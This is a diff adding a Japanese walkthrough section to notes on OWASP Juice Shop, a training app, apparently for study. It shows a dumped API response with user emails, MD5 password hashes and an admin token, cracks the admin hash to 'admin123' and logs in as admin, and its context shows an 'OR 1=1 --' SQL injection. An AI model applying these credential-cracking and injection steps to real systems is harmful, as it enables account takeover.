@@ -86,3 +86,71 @@ SQLが常に真となってしまう
 OR 1=1： uidの値に関係なく、検索条件を、真とさせる
 --： それ以降の内容をコメントとして無視させる
 ```
+
+### 9.Password Strength
+adminユーザでログインし、/administrationページに遷移した際、  
+デベロッパーツールのネットワークタブを確認すると下記を読み込んでいることがわかる
+```
+/rest/user/authentication-details/
+```
+上記のレスポンスを確認すると、全ユーザのメールアドレス、ハッシュパスワードが表示されていることが確認できる
+```
+{
+	"JSON": {
+		"status": "success",
+		"data": [
+			{
+				"id": 1,
+				"email": "admin@juice-sh.op",
+				"password": "0192023a7bbd73250516f069df18b500",
+				"createdAt": "2019-12-10T03:20:57.000Z",
+				"updatedAt": "2019-12-10T03:20:57.000Z",
+				"token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwiZW1haWwiOiJhZG1pbkBqdWljZS1zaC5vcCIsInBhc3N3b3JkIjoiMDE5MjAyM2E3YmJkNzMyNTA1MTZmMDY5ZGYxOGI1MDAiLCJjcmVhdGVkQXQiOiIyMDE5LTEyLTEwIDAzOjIwOjU3LjAwMCArMDA6MDAiLCJ1cGRhdGVkQXQiOiIyMDE5LTEyLTEwIDAzOjIwOjU3LjAwMCArMDA6MDAifSwiaWF0IjoxNTc1OTQ4NjU5LCJleHAiOjE1NzU5NjY2NTl9.sxtd19f_9DMGC1I-Taw0tfoEiN2_TcsFeDn2xQta7pY"
+			},
+			{
+				"id": 2,
+				"email": "jim@juice-sh.op",
+				"password": "e541ca7ecf72b8d1286474fc613e5e45",
+				"createdAt": "2019-12-10T03:20:57.000Z",
+				"updatedAt": "2019-12-10T03:20:57.000Z"
+			},
+			{
+				"id": 3,
+				"email": "bender@juice-sh.op",
+				"password": "0c36e517e3fa95aabf1bbffc6744a4ef",
+				"createdAt": "2019-12-10T03:20:57.000Z",
+				"updatedAt": "2019-12-10T03:20:57.000Z"
+			},
+			{
+				"id": 4,
+				"email": "bjoern.kimminich@googlemail.com",
+				"password": "448af65cf28e8adeab7ebb1ecff66f15",
+				"createdAt": "2019-12-10T03:20:57.000Z",
+				"updatedAt": "2019-12-10T03:20:57.000Z"
+			},
+			{
+				"id": 5,
+				"email": "ciso@juice-sh.op",
+				"password": "861917d5fa5f1172f931dc700d81a8fb",
+				"createdAt": "2019-12-10T03:20:57.000Z",
+				"updatedAt": "2019-12-10T03:20:57.000Z"
+			},
+			{
+				"id": 6,
+				"email": "support@juice-sh.op",
+				"password": "d57386e76107100a7d6c2782978b2e7b",
+				"createdAt": "2019-12-10T03:20:57.000Z",
+				"updatedAt": "2019-12-10T03:20:57.000Z"
+			}
+		]
+	},
+	"応答ペイロード": {
+		"EDITOR_CONFIG": {
+			"text": "{\"status\":\"success\",\"data\":[{\"id\":1,\"email\":\"admin@juice-sh.op\",\"password\":\"0192023a7bbd73250516f069df18b500\",\"createdAt\":\"2019-12-10T03:20:57.000Z\",\"updatedAt\":\"2019-12-10T03:20:57.000Z\",\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwiZW1haWwiOiJhZG1pbkBqdWljZS1zaC5vcCIsInBhc3N3b3JkIjoiMDE5MjAyM2E3YmJkNzMyNTA1MTZmMDY5ZGYxOGI1MDAiLCJjcmVhdGVkQXQiOiIyMDE5LTEyLTEwIDAzOjIwOjU3LjAwMCArMDA6MDAiLCJ1cGRhdGVkQXQiOiIyMDE5LTEyLTEwIDAzOjIwOjU3LjAwMCArMDA6MDAifSwiaWF0IjoxNTc1OTQ4NjU5LCJleHAiOjE1NzU5NjY2NTl9.sxtd19f_9DMGC1I-Taw0tfoEiN2_TcsFeDn2xQta7pY\"},{\"id\":2,\"email\":\"jim@juice-sh.op\",\"password\":\"e541ca7ecf72b8d1286474fc613e5e45\",\"createdAt\":\"2019-12-10T03:20:57.000Z\",\"updatedAt\":\"2019-12-10T03:20:57.000Z\"},{\"id\":3,\"email\":\"bender@juice-sh.op\",\"password\":\"0c36e517e3fa95aabf1bbffc6744a4ef\",\"createdAt\":\"2019-12-10T03:20:57.000Z\",\"updatedAt\":\"2019-12-10T03:20:57.000Z\"},{\"id\":4,\"email\":\"bjoern.kimminich@googlemail.com\",\"password\":\"448af65cf28e8adeab7ebb1ecff66f15\",\"createdAt\":\"2019-12-10T03:20:57.000Z\",\"updatedAt\":\"2019-12-10T03:20:57.000Z\"},{\"id\":5,\"email\":\"ciso@juice-sh.op\",\"password\":\"861917d5fa5f1172f931dc700d81a8fb\",\"createdAt\":\"2019-12-10T03:20:57.000Z\",\"updatedAt\":\"2019-12-10T03:20:57.000Z\"},{\"id\":6,\"email\":\"support@juice-sh.op\",\"password\":\"d57386e76107100a7d6c2782978b2e7b\",\"createdAt\":\"2019-12-10T03:20:57.000Z\",\"updatedAt\":\"2019-12-10T03:20:57.000Z\"}]}",
+			"mode": "application/json"
+		}
+	}
+}
+```
+ハッシュパスワードで検索をしてみると、それが```admin123```という文字列のハッシュであることがわかる  
+上記の情報使用し、adminユーザとしてログインし、達成
